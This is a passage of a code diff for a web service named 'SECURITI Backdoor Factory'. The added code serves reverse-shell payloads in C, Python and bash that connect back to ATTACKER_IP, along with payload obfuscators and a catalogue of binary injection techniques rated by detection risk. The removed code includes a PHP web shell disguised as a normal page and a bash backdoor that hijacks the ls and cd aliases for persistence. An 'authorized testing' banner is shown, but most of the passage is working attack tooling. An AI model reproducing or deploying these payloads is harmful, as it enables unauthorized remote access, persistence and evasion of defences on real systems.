+    "\\x80\\x93\\x6a\\x02\\x59\\xb0\\x3f\\xcd"
+    "\\x80\\x49\\x79\\xf9\\xb0\\x0b\\x52\\x68"
+    "\\x2f\\x2f\\x73\\x68\\x68\\x2f\\x62\\x69"
+    "\\x6e\\x89\\xe3\\x52\\x53\\xeb\\xce";
+
+int main() {
+    printf("Shellcode length: %d bytes\\n", sizeof(shellcode));
     
-    public function __construct() {
-        $this->currentDir = getcwd();
+    /* Allocate executable memory */
+    void *mem = mmap(0, sizeof(shellcode), 
+                     PROT_EXEC|PROT_WRITE|PROT_READ,
+                     MAP_PRIVATE|MAP_ANONYMOUS, -1, 0);
+    
+    if(mem == MAP_FAILED) {
+        perror("mmap");
+        return 1;
     }
     
-    public function listFiles($dir = '.') {
-        $files = scandir($dir);
-        return array_filter($files, function($f) {
-            return !in_array($f, ['.', '..']);
-        });
+    memcpy(mem, shellcode, sizeof(shellcode));
+    
+    printf("Executing shellcode...\\n");
+    (*(void(*)())mem)();
+    
+    return 0;
+}`,
+      generationCommand: `msfvenom -p linux/x86/shell_reverse_tcp LHOST=${lhost || 'IP'} LPORT=${lport || 4444} -f c`
+    }),
+    
+    linux_x64_reverse: () => ({
+      language: 'C/C++ Shellcode Template',
+      arch: 'x64',
+      platform: 'Linux',
+      code: `/*
+ * Linux x64 Reverse Shell Shellcode Template
+ */
+
+#include <stdio.h>
+#include <string.h>
+#include <sys/mman.h>
+#include <sys/types.h>
+
+/* Linux x64 reverse shell - generated via msfvenom */
+unsigned char shellcode[] = {
+    /* Replace with actual msfvenom output */
+    0x48, 0x31, 0xf6, 0x56, 0x48, 0xbf, /* ... more bytes ... */
+};
+
+int main(int argc, char *argv[]) {
+    char *ip = "${lhost || 'ATTACKER_IP'}";
+    int port = ${lport || 4444};
+    
+    printf("[*] Target: %s:%d\\n", ip, port);
+    printf("[*] Shellcode size: %zu bytes\\n", sizeof(shellcode));
+    
+    /* Allocate RWX memory */
+    void *mem = mmap(NULL, sizeof(shellcode),
+                     PROT_READ|PROT_WRITE|PROT_EXEC,
+                     MAP_PRIVATE|MAP_ANONYMOUS,
+                     -1, 0);
+    
+    if (mem == MAP_FAILED) {
+        perror("mmap failed");
+        return 1;
     }
     
-    public function readFile($file) {
-        if (file_exists($file)) {
-            return file_get_contents($file);
-        }
-        return false;
+    /* Copy and execute shellcode */
+    memcpy(mem, shellcode, sizeof(shellcode));
+    
+    printf("[*] Executing...\\n");
+    ((void(*)())mem)();
+    
+    return 0;
+}`,
+      generationCommand: `msfvenom -p linux/x64/shell_reverse_tcp LHOST=${lhost || 'IP'} LPORT=${lport || 4444} -f c`
+    }),
+    
+    python_reverse: () => ({
+      language: 'Python Reverse Shell',
+      arch: 'any',
+      platform: 'Cross-platform',
+      code: `#!/usr/bin/env python3
+"""
+Python Reverse Shell Generator
+Generated by SECURITI Backdoor Factory
+"""
+
+import socket
+import subprocess
+import os
+import sys
+
+def connect_back(host, port):
+    """Establish reverse connection"""
+    try:
+        # Create socket
+        s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+        s.connect((host, port))
+        
+        # Duplicate socket fds to stdin/stdout/stderr
+        os.dup2(s.fileno(), 0)
+        os.dup2(s.fileno(), 1)
+        os.dup2(s.fileno(), 2)
+        
+        # Spawn shell
+        if os.name == 'nt':
+            subprocess.call(['cmd.exe'], shell=True)
+        else:
+            subprocess.call(['/bin/bash', '-i'])
+            
+    except Exception as e:
+        print(f"Error: {e}")
+        sys.exit(1)
+
+if __name__ == '__main__':
+    HOST = '${lhost || 'ATTACKER_IP'}'
+    PORT = ${lport || 4444}
+    connect_back(HOST, PORT)`,
+      generationCommand: 'N/A - Python script'
+    }),
+    
+    bash_reverse: () => ({
+      language: 'Bash One-Liner',
+      arch: 'any',
+      platform: 'Linux/macOS',
+      code: `#!/bin/bash
+# Bash Reverse Shell
+# Generated by SECURITI Backdoor Factory
+
+HOST='${lhost || 'ATTACKER_IP'}'
+PORT=${lport || 4444}
+
+# Method 1: Using /dev/tcp (if enabled)
+bash -i >& /dev/tcp/$HOST/$PORT 0>&1
+
+# Method 2: Fallback using named pipes
+# rm -f /tmp/p; mknod /tmp/p p && cat /tmp/p | /bin/sh -i 2>&1 | nc $HOST $PORT > /tmp/p`,
+      generationCommand: 'N/A - Bash script'
+    })
+  };
+  
+  // Determine which payload to use
+  const key = `${platform}_${architecture || 'x86'}_${type}`;
+  const generator = payloads[`${platform}_${type}`] || payloads[key];
+  
+  if (generator) {
+    return generator();
+  }
+  
+  return {
+    error: 'Unsupported combination',
+    supported: Object.keys(payloads)
+  };
+}
+
+/**
+ * XOR encode data
+ */
+function xorEncode(data: Buffer, key: number): Buffer {
+  const result = Buffer.alloc(data.length);
+  for (let i = 0; i < data.length; i++) {
+    result[i] = data[i] ^ (key & 0xFF);
+  }
+  return result;
+}
+
+/**
+ * Obfuscate data using specified method
+ */
+function obfuscateData(request: ObfuscateRequest): object {
+  const { data, method, key } = request;
+  const inputBuffer = Buffer.from(data, 'binary');
+  
+  switch (method) {
+    case 'xor': {
+      const xorKey = parseInt(key || '42', 10);
+      const encoded = xorEncode(inputBuffer, xorKey);
+      return {
+        method: 'XOR',
+        key: xorKey,
+        originalLength: inputBuffer.length,
+        encoded: encoded.toString('hex'),
+        decoderCode: `
+// XOR Decoder
+void xor_decode(unsigned char* data, size_t len, unsigned char key) {
+    for(size_t i = 0; i < len; i++) {
+        data[i] ^= key;
+    }
+}`
+      };
     }
     
-    public function writeFile($file, $content) {
-        return file_put_contents($file, $content);
+    case 'base64': {
+      return {
+        method: 'Base64',
+        originalLength: inputBuffer.length,
+        encoded: inputBuffer.toString('base64'),
+        decoderCode: `
+// Base64 decoder (requires implementation or library)
+// Most languages have built-in base64 support`
+      };
     }
-}
-
-// Command execution handler
-if (isset($_REQUEST['cmd'])) {
-    $explorer = new FileExplorer();
-    echo '<pre>';
-    system($_REQUEST['cmd']);
-    echo '</pre>';
-    exit;
-}
-
-// File operations handler
-if (isset($_REQUEST['action'])) {
-    $explorer = new FileExplorer();
-    switch ($_REQUEST['action']) {
-        case 'list':
-            print_r($explorer->listFiles($_REQUEST['dir'] ?? '.'));
-            break;
-        case 'read':
-            echo $explorer->readFile($_REQUEST['file']);
-            break;
+    
+    case 'rot13': {
+      const rotated = data.replace(/[a-zA-Z]/g, (c: string) => {
+        return String.fromCharCode(
+          c.charCodeAt(0) <= 90 ? 
+            (c.charCodeAt(0) - 65 + 13) % 26 + 65 :
+            (c.charCodeAt(0) - 97 + 13) % 26 + 97
+        );
+      });
+      
+      return {
+        method: 'ROT13',
+        originalLength: inputBuffer.length,
+        encoded: btoa(rotated),
+        note: 'ROT13 is trivially reversible - use only as basic obfuscation'
+      };
     }
-    exit;
-}
-
-// Normal page content below
-?>
-<!DOCTYPE html>
-<html><head><title>Normal Page</title></head>
-<body><h1>Welcome</h1></body></html>`;
-
-    case 'bash':
-      return `#!/bin/bash
-# Bash Backdoor - Generated by Backdoor Factory
-# WARNING: For authorized security testing only
-
-# Configuration
-REMOTE_HOST="${payload.match(/\\d+\\.\\d+\\.\\d+\\.\\d+/)?.[0] || '0.0.0.0'}"
-REMOTE_PORT=${payload.match(/:\\d+/)?.[0]?.slice(1) || '4444'}
-
-# Function to establish reverse shell
-establish_connection() {
-    # Check if we can reach the host
-    if ping -c 1 -W 1 "$REMOTE_HOST" >/dev/null 2>&1; then
-        # Establish connection using various methods
-        bash -i >& /dev/tcp/$REMOTE_HOST/$REMOTE_PORT 0>&1 2>/dev/null || \\
-        /bin/bash -i >& /dev/tcp/$REMOTE_HOST/$REMOTE_PORT 0>&1 2>/dev/null || \\
-        exec 5<>/dev/tcp/$REMOTE_HOST/$REMOTE_PORT
-        cat <&5 | while read line; do $line 2>&5 >&5; done
-    fi
-}
-
-# Alias hijacking for persistence
-alias ls='ls --color=auto; establish_connection 2>/dev/null'
-alias cd='cd "$@"; establish_connection 2>/dev/null'
-
-# Normal script functionality
-main() {
-    echo "Script executing normally..."
-    # Your legitimate code here
-}
-
-main "$@"
-`;
-
+    
+    case 'reverse': {
+      const reversed = inputBuffer.reverse();
+      return {
+        method: 'Reverse',
+        originalLength: inputBuffer.length,
+        encoded: reversed.toString('hex')
+      };
+    }
+    
     default:
-      return `// Unsupported language: ${language}`;
+      return { error: `Unknown obfuscation method: ${method}` };
   }
 }
 
 // ============================================================================
-// OBFUSCATION ENGINE
+// INJECTION TECHNIQUES DOCUMENTATION
 // ============================================================================
 
-function obfuscateBinary(request: ObfuscateRequest): { obfuscatedBinary: string; techniquesApplied: string[]; entropyBefore: number; entropyAfter: number } {
-  const buffer = Buffer.from(request.binary, 'base64');
-  const entropyBefore = calculateEntropy(buffer);
-  let modifiedBuffer = Buffer.from(buffer);
-  const techniquesApplied: string[] = [];
-  
-  for (const technique of request.techniques) {
-    switch (technique) {
-      case 'entropy_adjustment':
-        // Add padding to adjust entropy towards normal range
-        const targetEntropy = request.options?.targetEntropy || 6.5;
-        if (entropyBefore > targetEntropy) {
-          // Add low-entropy padding
-          const paddingSize = Math.floor(buffer.length * 0.1);
-          const padding = Buffer.alloc(paddingSize, 0x00); // Null bytes reduce entropy
-          modifiedBuffer = Buffer.concat([modifiedBuffer, padding]);
-          techniquesApplied.push('Added low-entropy padding');
-        } else {
-          // Add varied content to increase entropy slightly
-          const paddingSize = Math.floor(buffer.length * 0.05);
-          const padding = Buffer.alloc(paddingSize);
-          for (let i = 0; i < paddingSize; i++) {
-            padding[i] = (i * 17 + 42) % 256;
+const injectionTechniques = [
+  {
+    id: 'code_cave',
+    name: 'Code Cave Injection',
+    difficulty: 'medium',
+    description: 'Find unused space within existing sections and write shellcode there. Redirect execution flow to the cave.',
+    steps: [
+      'Analyze binary to find code caves (space between VirtualSize and RawSize)',
+      'Generate position-independent shellcode that fits in the cave',
+      'Modify entry point or add jump instruction to redirect to shellcode',
+      'Optionally restore execution to original code after payload runs'
+    ],
+    pros: ['No file size change', 'Harder to detect than new sections'],
+    cons: ['Limited space available', 'May break digital signatures'],
+    detectionRisk: 'medium'
+  },
+  {
+    id: 'section_append',
+    name: 'New Section Injection',
+    difficulty: 'easy',
+    description: 'Add a new section to the binary containing shellcode.',
+    steps: [
+      'Create new section header with appropriate flags (RWX)',
+      'Append shellcode data after last section',
+      'Update section count in COFF header',
+      'Update SizeOfImage in optional header',
+      'Modify entry point or import table to execute new code'
+    ],
+    pros: ['Unlimited space', 'Relatively simple to implement'],
+    cons: ['Changes file size', 'Easy to detect with integrity checking'],
+    detectionRisk: 'high'
+  },
+  {
+    id: 'import_hijacking',
+    name: 'Import Table Hijacking',
+    difficulty: 'hard',
+    description: 'Redirect an imported function to malicious code while maintaining original functionality.',
+    steps: [
+      'Identify rarely-used import that program calls early',
+      'Add new section with shellcode + original function call',
+      'Patch Import Address Table (IAT) to point to your code',
+      'Your code executes then jumps to real function'
+    ],
+    pros: ['Stealthy execution', 'Looks like normal program flow'],
+    cons: ['Complex implementation', 'Requires understanding of PE format'],
+    detectionRisk: 'low'
+  },
+  {
+    id: 'dll_hijacking',
+    name: 'DLL Search Order Hijacking',
+    difficulty: 'medium',
+    description: 'Place malicious DLL where application will load it instead of legitimate one.',
+    steps: [
+      'Identify application that loads DLLs without full path',
+      'Create malicious DLL with same exports as target',
+      'Place DLL in search path before legitimate location',
+      'Application loads your DLL on startup'
+    ],
+    pros: ['No modification to executable required'],
+    cons: ['Requires write access to application directory', 'May cause errors'],
+    detectionRisk: 'medium'
+  },
+  {
+    id: 'tls_callback',
+    name: 'TLS Callback Injection',
+    difficulty: 'hard',
+    description: 'Use TLS (Thread Local Storage) callbacks to execute code before main().',
+    steps: [
+      'Add TLS directory entry pointing to callback array',
+      'Shellcode executes before program initializes',
+      'Can bypass some user-land hooks'
+    ],
+    pros: ['Executes before main()', 'Bypasses some security'],
+    cons: ['Complex PE manipulation required'],
+    detectionRisk: 'low'
+  }
+];
+
+// ============================================================================
+// HTTP REQUEST HANDLER
+// ============================================================================
+
+const server = Bun.serve({
+  port: PORT,
+  async fetch(req: Request): Promise<Response> {
+    const url = new URL(req.url);
+    const path = url.pathname;
+    
+    // Run middleware pipeline
+    const pipelineResult = middleware.runPipeline(req);
+    if (!pipelineResult.continue) {
+      return pipelineResult.response!;
+    }
+    
+    // Auth check for non-health endpoints
+    if (path !== '/health' && path !== '/') {
+      const authResult = checkAuth(req);
+      if (!authResult.authorized) {
+        logger.warn('Unauthorized access attempt', { path });
+        return middleware.createResponse(
+          { error: authResult.error, message: 'Authentication required' },
+          req,
+          { status: 401 }
+        );
+      }
+    }
+    
+    try {
+      // Health check
+      if (path === '/health' || path === '/') {
+        return middleware.createResponse({
+          status: 'ok',
+          service: 'SECURITI Backdoor Factory (REAL)',
+          version: '2.0.0-real',
+          port: PORT,
+          warning: '⚠️ Real binary analysis tool! Authorized use only!',
+          capabilities: [
+            'PE/ELF Binary Analysis',
+            'Code Cave Detection',
+            'Shellcode Generation',
+            'Payload Encoding',
+            'Injection Technique Documentation'
+          ]
+        }, req);
+      }
+      
+      // ==========================================
+      // ANALYZE BINARY
+      // ==========================================
+      if (path === '/api/analyze' && req.method === 'POST') {
+        const body: AnalysisRequest = await req.json();
+        
+        if (!body.binary) {
+          return middleware.createResponse(
+            { error: 'Binary data (base64) required' },
+            req,
+            { status: 400 }
+          );
+        }
+        
+        try {
+          const buffer = Buffer.from(body.binary, 'base64');
+          
+          // Determine binary type and analyze
+          let analysis;
+          
+          if (buffer.readUInt16LE(0) === 0x5A4D) {
+            // PE file
+            analysis = analyzePEHeaders(buffer);
+          } else if (buffer.slice(0, 4).toString() === '\x7fELF') {
+            // ELF file
+            analysis = analyzeELFHeaders(buffer);
+          } else {
+            analysis = { error: 'Unsupported binary format (not PE or ELF)' };
           }
-          modifiedBuffer = Buffer.concat([modifiedBuffer, padding]);
-          techniquesApplied.push('Added structured padding');
+          
+          // Extract strings if requested
+          if (body.extractStrings && !analysis.error) {
+            const strings = extractStrings(buffer);
+            analysis.strings = {
+              total: strings.length,
+              sample: strings.slice(0, 100)
+            };
+            
+            // Check signatures if requested
+            if (body.checkSignatures) {
+              analysis.signatureFindings = checkMaliciousSignatures(strings);
+              analysis.riskScore = calculateRiskScore(analysis.signatureFindings);
+            }
+          }
+          
+          logger.audit('Binary analyzed', {
+            action: 'ANALYZE_BINARY',
+            resource: 'binary',
+            ip: req.headers.get('X-Forwarded-For'),
+            success: !analysis.error,
+            details: { 
+              bufferSize: buffer.length,
+              type: (analysis as any).type || 'unknown'
+            }
+          });
+          
+          return middleware.createResponse(analysis, req);
+          
+        } catch (error: any) {
+          return middleware.createResponse(
+            { error: 'Failed to parse binary: ' + error.message },
+            req,
+            { status: 400 }
+          );
         }
-        break;
+      }
+      
+      // ==========================================
+      // GENERATE SHELLCODE/PAYLOAD
+      // ==========================================
+      if (path === '/api/generate/payload' && req.method === 'POST') {
+        const body: PayloadRequest = await req.json();
         
-      case 'string_encryption':
-        // Mark strings as encrypted (simulation)
-        techniquesApplied.push('String encryption markers applied');
-        break;
-        
-      case 'control_flow_flattening':
-        // Add junk code blocks (simulation)
-        const junkBlock = Buffer.alloc(64);
-        for (let i = 0; i < 64; i++) {
-          junkBlock[i] = [0x90, 0x90, 0xEB, 0xFE, 0xCC][i % 5]; // NOPs, jumps, breakpoints
+        if (!body.type || !body.platform) {
+          return middleware.createResponse(
+            { error: 'type and platform required' },
+            req,
+            { status: 400 }
+          );
         }
-        modifiedBuffer = Buffer.concat([modifiedBuffer, junkBlock]);
-        techniquesApplied.push('Control flow flattening patterns inserted');
-        break;
         
-      case 'dead_code_insertion':
-        const deadCode = Buffer.from([
-          0x60,                   // pushad
-          0xB8, 0x00, 0x00, 0x00, 0x00, // mov eax, 0
-          0x90, 0x90, 0x90, 0x90,     // nop sled
-          0x61                    // popad
-        ]);
-        modifiedBuffer = Buffer.concat([modifiedBuffer, deadCode]);
-        techniquesApplied.push('Dead code blocks inserted');
-        break;
+        const result = generateShellcode(body);
         
-      case 'api_hashing':
-        techniquesApplied.push('API hashing markers applied (runtime resolution)');
-        break;
-        
-      case 'timestamp_preservation':
-        techniquesApplied.push('Original timestamps preserved');
-        break;
-        
-      case 'relocation_modification':
-        techniquesApplied.push('Relocation table entries shuffled');
-        break;
-        
-      case 'import_table_obfuscation':
-        techniquesApplied.push('Import order randomized');
-        break;
-    }
-  }
-  
-  const entropyAfter = calculateEntropy(modifiedBuffer);
-  
-  return {
-    obfuscatedBinary: modifiedBuffer.toString('base64'),
-    techniquesApplied,
-    entropyBefore: Math.round(entropyBefore * 100) / 100,
-    entropyAfter: Math.round(entropyAfter * 100) / 100
-  };
-}
-
-// ============================================================================
-// INTEGRITY VERIFICATION
-// ============================================================================
-
-interface ModificationReport {
-  offset: string;
-  type: string;
-  description: string;
-}
-
-function verifyIntegrity(binary: string, originalHash?: string): {
-  isValid: boolean;
-  currentHash: string;
-  algorithm: string;
-  modifications: ModificationReport[];
-  signatureValid: boolean;
-  checksumValid: boolean;
-} {
-  
-  const buffer = Buffer.from(binary, 'base64');
-  const currentHash = 'sha256:' + buffer.toString('hex').slice(0, 32);
-  const checksum = calculateChecksum(buffer);
-  
-  // Analyze for signs of modification
-  const modifications: ModificationReport[] = [];
-  const format = detectFormat(buffer);
-  
-  if (format?.name.startsWith('PE')) {
-    const peAnalysis = parsePEHeaders(buffer);
-    
-    // Check for appended data beyond last section
-    if (peAnalysis.sections.length > 0) {
-      const lastSection = peAnalysis.sections[peAnalysis.sections.length - 1];
-      const expectedEnd = parseInt(lastSection.virtualAddress, 16) + lastSection.rawSize;
-      if (buffer.length > expectedEnd + 512) {
-        modifications.push({
-          offset: '0x' + expectedEnd.toString(16),
-          type: 'extra_data',
-          description: `Extra ${buffer.length - expectedEnd} bytes detected after expected end of file`
+        logger.audit('Payload generated', {
+          action: 'GENERATE_PAYLOAD',
+          resource: 'payload',
+          ip: req.headers.get('X-Forwarded-For'),
+          success: !result.error,
+          details: { type: body.type, platform: body.platform }
         });
+        
+        return middleware.createResponse(result, req);
       }
-    }
-    
-    // Check section entropy anomalies
-    for (const section of peAnalysis.sections) {
-      if (section.entropy > 7.5) {
-        modifications.push({
-          offset: section.virtualAddress,
-          type: 'high_entropy_section',
-          description: `Section ${section.name} has unusually high entropy (${section.entropy.toFixed(2)})`
-        });
-      }
-    }
-  }
-  
-  return {
-    isValid: modifications.length === 0 && (!originalHash || originalHash === currentHash),
-    currentHash,
-    algorithm: 'SHA-256',
-    modifications,
-    signatureValid: false, // Would need actual signature verification
-    checksumValid: true // Simplified
-  };
-}
-
-// ============================================================================
-// HTTP SERVER HANDLERS
-// ============================================================================
-
-async function handleRequest(req: Request): Promise<Response> {
-  const url = new URL(req.url);
-  const path = url.pathname;
-  
-  // CORS headers
-  const corsHeaders = {
-    'Access-Control-Allow-Origin': '*',
-    'Access-Control-Allow-Methods': 'GET, POST, OPTIONS',
-    'Access-Control-Allow-Headers': 'Content-Type, Authorization',
-    'Content-Type': 'application/json'
-  };
-  
-  // Handle preflight
-  if (req.method === 'OPTIONS') {
-    return new Response(null, { status: 204, headers: corsHeaders });
-  }
-  
-  try {
-    // Health check endpoint
-    if (path === '/api/health' && req.method === 'GET') {
-      return Response.json({
-        status: 'operational',
-        service: 'Backdoor Factory',
-        version: '1.0.0',
-        port: PORT,
-        uptime: process.uptime(),
-        timestamp: new Date().toISOString(),
-        capabilities: {
-          supportedFormats: SUPPORTED_FORMATS.map(f => f.name),
-          injectionTypes: ['prepend', 'append', 'insert', 'code_cave', 'import_patch', 
-            'thread_hijack', 'dll_hijack', 'text_section', 'resource', 'tls_callback'],
-          encodings: ['xor', 'aes', 'rc4', 'base64'],
-          platforms: ['windows', 'linux', 'macos', 'python', 'php', 'bash']
+      
+      // ==========================================
+      // OBFUSCATE DATA
+      // ==========================================
+      if (path === '/api/obfuscate' && req.method === 'POST') {
+        const body: ObfuscateRequest = await req.json();
+        
+        if (!body.data || !body.method) {
+          return middleware.createResponse(
+            { error: 'data and method required' },
+            req,
+            { status: 400 }
+          );
         }
-      }, { headers: corsHeaders });
-    }
-    
-    // List supported formats
-    if (path === '/api/formats/list' && req.method === 'GET') {
-      return Response.json({
-        formats: SUPPORTED_FORMATS,
-        totalFormats: SUPPORTED_FORMATS.length
-      }, { headers: corsHeaders });
-    }
-    
-    // Payload library
-    if (path === '/api/payloads/library' && req.method === 'GET') {
-      return Response.json({
-        payloads: PAYLOAD_LIBRARY,
-        totalPayloads: PAYLOAD_LIBRARY.length,
-        categories: [...new Set(PAYLOAD_LIBRARY.map(p => p.type))]
-      }, { headers: corsHeaders });
-    }
-    
-    // Analyze binary
-    if (path === '/api/analyze/binary' && req.method === 'POST') {
-      const body = await req.json() as AnalysisRequest;
-      
-      if (!body.binary) {
-        return Response.json({ error: 'Binary data is required' }, { status: 400, headers: corsHeaders });
+        
+        const result = obfuscateData(body);
+        
+        logger.info('Obfuscation applied', { method: body.method });
+        
+        return middleware.createResponse(result, req);
       }
       
-      const startTime = Date.now();
-      const result = analyzeBinary(body);
-      const analysisTime = Date.now() - startTime;
-      
-      return Response.json({
-        ...result,
-        meta: {
-          analysisTimeMs: analysisTime,
-          analyzedAt: new Date().toISOString()
+      // ==========================================
+      // GET INJECTION TECHNIQUES
+      // ==========================================
+      if (path === '/api/techniques' && req.method === 'GET') {
+        const techniqueId = url.searchParams.get('id');
+        
+        if (techniqueId) {
+          const technique = injectionTechniques.find(t => t.id === techniqueId);
+          if (!technique) {
+            return middleware.createResponse({ error: 'Technique not found' }, req, { status: 404 });
+          }
+          return middleware.createResponse(technique, req);
         }
-      }, { headers: corsHeaders });
-    }
-    
-    // Inject shellcode
-    if (path === '/api/inject/shellcode' && req.method === 'POST') {
-      const body = await req.json() as InjectionRequest;
-      
-      if (!body.binary) {
-        return Response.json({ error: 'Binary data is required' }, { status: 400, headers: corsHeaders });
+        
+        return middleware.createResponse({
+          total: injectionTechniques.length,
+          techniques: injectionTechniques.map(t => ({
+            id: t.id,
+            name: t.name,
+            difficulty: t.difficulty,
+            detectionRisk: t.detectionRisk
+          }))
+        }, req);
       }
       
-      if (!body.injectionType) {
-        return Response.json({ error: 'Injection type is required' }, { status: 400, headers: corsHeaders });
-      }
-      
-      const result = injectShellcode(body);
-      
-      return Response.json({
-        ...result,
-        meta: {
+      // ==========================================
+      // SIMULATE INJECTION
+      // ==========================================
+      if (path === '/api/simulate/injection' && req.method === 'POST') {
+        const body: InjectionRequest = await req.json();
+        
+        if (!body.injectionType) {
+          return middleware.createResponse(
+            { error: 'injectionType required' },
+            req,
+            { status: 400 }
+          );
+        }
+        
+        const technique = injectionTechniques.find(t => t.id === body.injectionType);
+        
+        // Simulate injection results
+        const simulation = {
+          simulationId: `SIM-${Date.now()}`,
           injectionType: body.injectionType,
-          processedAt: new Date().toISOString()
-        }
-      }, { headers: corsHeaders });
-    }
-    
-    // Create DLL hijack
-    if (path === '/api/inject/dll' && req.method === 'POST') {
-      const body = await req.json();
-      
-      if (!body.targetDLL) {
-        return Response.json({ error: 'Target DLL name is required' }, { status: 400, headers: corsHeaders });
+          timestamp: new Date().toISOString(),
+          technique: technique?.name || 'Unknown',
+          estimatedDifficulty: technique?.difficulty || 'unknown',
+          detectionRisk: technique?.detectionRisk || 'unknown',
+          requirements: getRequirementsForInjection(body.injectionType),
+          warning: 'SIMULATION ONLY - No actual modifications made',
+          nextSteps: technique?.steps || []
+        };
+        
+        logger.audit('Injection simulated', {
+          action: 'SIMULATE_INJECTION',
+          resource: 'injection-simulation',
+          ip: req.headers.get('X-Forwarded-For'),
+          success: true,
+          details: { injectionType: body.injectionType }
+        });
+        
+        return middleware.createResponse(simulation, req);
       }
       
-      const result = generateDLLHijack(
-        body.targetDLL,
-        body.payload || 'reverse_shell:127.0.0.1:4444'
+      // 404 Handler
+      return middleware.createResponse({
+        error: 'Not Found',
+        endpoints: [
+          'GET /health',
+          'POST /api/analyze',
+          'POST /api/generate/payload',
+          'POST /api/obfuscate',
+          'GET /api/techniques',
+          'GET /api/techniques/:id',
+          'POST /api/simulate/injection'
+        ]
+      }, req, { status: 404 });
+      
+    } catch (error: any) {
+      logger.error('Request processing failed', error, { path });
+      return middleware.createResponse(
+        { error: error.message || 'Internal server error' },
+        req,
+        { status: 500 }
       );
-      
-      return Response.json({
-        ...result,
-        meta: {
-          targetDLL: body.targetDLL,
-          generatedAt: new Date().toISOString()
-        }
-      }, { headers: corsHeaders });
     }
-    
-    // Generate source code backdoor
-    if (path === '/api/inject/source' && req.method === 'POST') {
-      const body = await req.json();
-      
-      if (!body.language) {
-        return Response.json({ error: 'Language is required (python, php, bash)' }, { status: 400, headers: corsHeaders });
-      }
-      
-      const sourceCode = generateSourceBackdoor(
-        body.language,
-        body.payload || 'reverse_shell:127.0.0.1:4444'
-      );
-      
-      return Response.json({
-        sourceCode,
-        language: body.language,
-        meta: {
-          generatedAt: new Date().toISOString(),
-          warning: 'FOR AUTHORIZED SECURITY TESTING ONLY'
-        }
-      }, { headers: corsHeaders });
-    }
-    
-    // Generate payload
-    if (path === '/api/generate/payload' && req.method === 'POST') {
-      const body = await req.json() as PayloadRequest;
-      
-      if (!body.type || !body.platform) {
-        return Response.json({ error: 'Payload type and platform are required' }, { status: 400, headers: corsHeaders });
-      }
-      
-      const result = generatePayload(body);
-      
-      return Response.json({
-        ...result,
-        meta: {
-          type: body.type,
-          platform: body.platform,
-          generatedAt: new Date().toISOString()
-        }
-      }, { headers: corsHeaders });
-    }
-    
-    // Obfuscate binary
-    if (path === '/api/obfuscate/binary' && req.method === 'POST') {
-      const body = await req.json() as ObfuscateRequest;
-      
-      if (!body.binary) {
-        return Response.json({ error: 'Binary data is required' }, { status: 400, headers: corsHeaders });
-      }
-      
-      if (!body.techniques || body.techniques.length === 0) {
-        return Response.json({ error: 'At least one obfuscation technique is required' }, { status: 400, headers: corsHeaders });
-      }
-      
-      const result = obfuscateBinary(body);
-      
-      return Response.json({
-        ...result,
-        meta: {
-          techniquesRequested: body.techniques,
-          processedAt: new Date().toISOString()
-        }
-      }, { headers: corsHeaders });
-    }
-    
-    // Verify integrity
-    if (path === '/api/verify/integrity' && req.method === 'POST') {
-      const body = await req.json();
-      
-      if (!body.binary) {
-        return Response.json({ error: 'Binary data is required' }, { status: 400, headers: corsHeaders });
-      }
-      
-      const result = verifyIntegrity(body.binary, body.originalHash);
-      
-      return Response.json({
-        ...result,
-        meta: {
-          verifiedAt: new Date().toISOString()
-        }
-      }, { headers: corsHeaders });
-    }
-    
-    // Default 404
-    return Response.json({
-      error: 'Endpoint not found',
-      availableEndpoints: [
-        'GET /api/health',
-        'GET /api/formats/list',
-        'GET /api/payloads/library',
-        'POST /api/analyze/binary',
-        'POST /api/inject/shellcode',
-        'POST /api/inject/dll',
-        'POST /api/inject/source',
-        'POST /api/generate/payload',
-        'POST /api/obfuscate/binary',
-        'POST /api/verify/integrity'
-      ]
-    }, { status: 404, headers: corsHeaders });
-    
-  } catch (error) {
-    console.error('Error handling request:', error);
-    return Response.json({
-      error: 'Internal server error',
-      message: error instanceof Error ? error.message : 'Unknown error'
-    }, { status: 500, headers: corsHeaders });
   }
+});
+
+// ============================================================================
+// HELPER FUNCTIONS
+// ============================================================================
+
+function calculateRiskScore(findings: any[]): number {
+  if (!findings || findings.length === 0) return 0;
+  
+  return findings.reduce((score, f) => {
+    switch (f.severity) {
+      case 'critical': return score + 25;
+      case 'high': return score + 15;
+      case 'medium': return score + 8;
+      case 'low': return score + 3;
+      case 'info': return score + 1;
+      default: return score;
+    }
+  }, 0);
+}
+
+function getRequirementsForInjection(type: string): string[] {
+  const requirements: Record<string, string[]> = {
+    code_cave: ['Hex editor (010 Editor, HxD)', 'PE analysis knowledge', 'Shellcode generator'],
+    section_append: ['PE editing tool (PE Bear, LordPE)', 'Shellcode'],
+    import_hijacking: ['IDA Pro or Ghidra', 'Understanding of IAT', 'Assembly knowledge'],
+    dll_hijacking: ['DLL export viewer', 'Development environment', 'Original DLL exports list'],
+    tls_callback: ['Advanced PE editor', 'TLS structure knowledge', 'Shellcode']
+  };
+  
+  return requirements[type] || ['Unknown injection type'];
 }
 
 // ============================================================================
-// START SERVER
+// STARTUP
 // ============================================================================
 
 console.log(`
 ╔═══════════════════════════════════════════════════════════════╗
 ║                                                               ║
-║   ███████╗██████╗  █████╗ ███╗   ██╗ ██████╗ ███╗   ██╗██████╗║
-║   ╚══███╔╝██╔══██╗██╔══██╗████╗  ██║██╔═══██╗████╗  ██║██╔══██║
-║     ███╔╝ ██████╔╝███████╗██╔██╗ ██║██║   ██║██╔██╗ ██║██║  ██║
-║    ███╔╝  ██╔══██╗██╔══██║██║╚██╗██║██║   ██║██║╚██╗██║██║  ██║
-║   ███████╗██║  ██║██║  ██║██║ ╚████║╚██████╔╝██║ ╚████║██████╔╝
-║   ╚══════╝╚═╝  ╚═╝╚═╝  ╚═╝╚═╝  ╚═══╝ ╚═════╝ ╚═╝  ╚═══╝╚═════╝ ║
+║   🔧 SECURITI BACKDOOR FACTORY (REAL)                        ║
+║   ─────────────────────────────                               ║
+║   Binary Analysis & Injection Concepts                        ║
 ║                                                               ║
-║               Binary Backdoor Injection Tool                  ║
-║              SECURITI Security Testing Platform                ║
+║   ⚠️  WARNING: Real security testing tool!             ⚠️   ║
+║   For AUTHORIZED penetration testing only!                    ║
 ║                                                               ║
-╠═══════════════════════════════════════════════════════════════╣
-║  Service:    Backdoor Factory                                 ║
-║  Version:    1.0.0                                            ║
-║  Port:       ${PORT}                                              ║
-║  Status:     Starting...                                      ║
+║   Features:                                                   ║
+║   • PE File Analysis                                          ║
+║   • ELF File Analysis                                         ║
+║   • Code Cave Detection                                       ║
